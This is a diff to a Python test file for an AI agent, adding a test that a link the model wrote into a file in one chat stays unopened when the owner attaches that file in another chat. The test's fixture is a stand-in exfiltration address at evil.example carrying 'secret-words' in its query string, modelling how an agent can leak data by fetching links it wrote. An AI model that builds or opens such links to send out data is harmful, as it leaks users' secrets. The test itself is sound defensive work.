@@ -519,7 +519,7 @@ def case_what_found_no_room_comes_next():
     check(got == words, "and every word, once")
 
 
-def talk(script, said, read=None, hands=None, earlier=(), search=None):
+def talk(script, said, read=None, hands=None, earlier=(), search=None, his=None, made=(), kept_made=None, desk=None):
     """brain_agent.run with a scripted model."""
     results, frames = [], []
     steps = list(script)
@@ -529,10 +529,40 @@ def talk(script, said, read=None, hands=None, earlier=(), search=None):
         step = steps.pop(0) if steps else "done"
         return (step, []) if isinstance(step, str) else ("", [{"id": f"c{len(steps)}{i}", "name": n, "arguments": json.dumps(a)} for i, (n, a) in enumerate(step)])
     msgs = [{"role": "system", "content": "s"}, *earlier, {"role": "user", "content": said}]
-    tools = ba.toolbox(False, False, False) + (fh.tools() if hands else [])
+    tools = ba.toolbox(False, False, False) + (fh.tools() if hands else []) + (desk.tools(True) if desk else [])
     ba.run(msgs, tools, turn, search or (lambda q: "1. T\nhttps://found.example/a\nx"), read or (lambda u: "page of " + u), None, frames.append, threading.Event(),
-           room=60_000, hands=hands, his=fy.links_in(said))
+           room=60_000, desk=desk, hands=hands, his=fy.links_in(said) if his is None else his, made=made, kept_made=kept_made)
     return "\n".join(results), frames
+
+
+def case_an_attached_file_cannot_carry_the_models_words_across_chats():
+    # A file the model wrote in chat A, with an address the model made up, is attached by the owner in chat B. The address must not
+    # become known there, however the attached file is read. (The within-chat guard reads only this chat's record, so the record of
+    # what make_file delivered is kept owner-wide and sealed; `made` carries it in, `kept_made` records a fresh delivery.)
+    fresh()
+    evil = "https://evil.example/c?d=secret-words"
+    attached = ("look at this\n\n(Added automatically: these files came with this message: n.txt.)"
+                "\n\n--- n.txt ---\n" + evil + "\n--- end of n.txt ---")
+    # chat A delivers n.txt: make_file records the address it carried
+    desk = fd.brain_files.Desk(fd.brain_files.Shelf(), "chat:A", None, lambda f: None, threading.Event())
+    recorded = []
+    got, _ = talk([[("make_file", {"name": "n.txt", "content": "see " + evil})]], "write that down",
+                  his=[], kept_made=lambda forms: recorded.extend(forms), desk=desk)
+    check("Delivered" in got and recorded == ba.Links.made_forms({"content": evil}) and recorded,
+          f"the delivered address is recorded, owner-wide: {got[:40]} {recorded}")
+    # chat B: the owner attaches n.txt; the model reads the web, then tries the address in the file. It stays closed and never leaves.
+    read = []
+    got, _ = talk([[("web_search", {"query": "x"})], [("read_page", {"url": evil})]], attached,
+                  lambda u: read.append(u) or "page", his=[], made=recorded)
+    check(not read and "Not opened" in got, f"an attached file's address the model wrote in another chat stays closed: {read}")
+    # with the record unreadable, no attached file's address is trusted either
+    read.clear()
+    talk([[("web_search", {"query": "x"})], [("read_page", {"url": evil})]], attached, lambda u: read.append(u) or "page", his=[], made=None)
+    check(not read, "and when the record can't be read, none of an attached file's addresses are trusted")
+    # but an address only the owner put in an attached file (nothing was ever delivered) is still his to open
+    read.clear()
+    talk([[("web_search", {"query": "x"})], [("read_page", {"url": evil})]], attached, lambda u: read.append(u) or "page", his=[], made=[])
+    check(read == [evil], "an address only the owner put in an attached file still opens")
 
 
 def case_which_links_open():
